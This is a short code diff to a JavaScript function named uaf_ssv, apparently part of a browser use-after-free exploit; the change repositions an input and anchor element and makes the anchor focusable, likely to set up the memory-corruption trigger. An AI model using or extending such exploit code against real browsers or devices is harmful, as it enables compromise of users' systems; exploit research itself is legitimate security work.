@@ -192,11 +192,13 @@ async function uaf_ssv(fsets, index, save_pop = false) {
     const views = [];
     const input = document.createElement('input');
     input.style.position = 'absolute';
-    input.style.top = '-100px';
+    input.style.top = '0px';
     const foo = document.createElement('a');
     foo.id = 'foo';
+    foo.href = '#foo';
+    foo.tabIndex = 0;
     foo.style.position = 'absolute';
-    foo.style.top = '-100px';
+    foo.style.top = '1500px';
 
     // debug_log(`ssv_len: ${hex(ssv_len)}`);
 
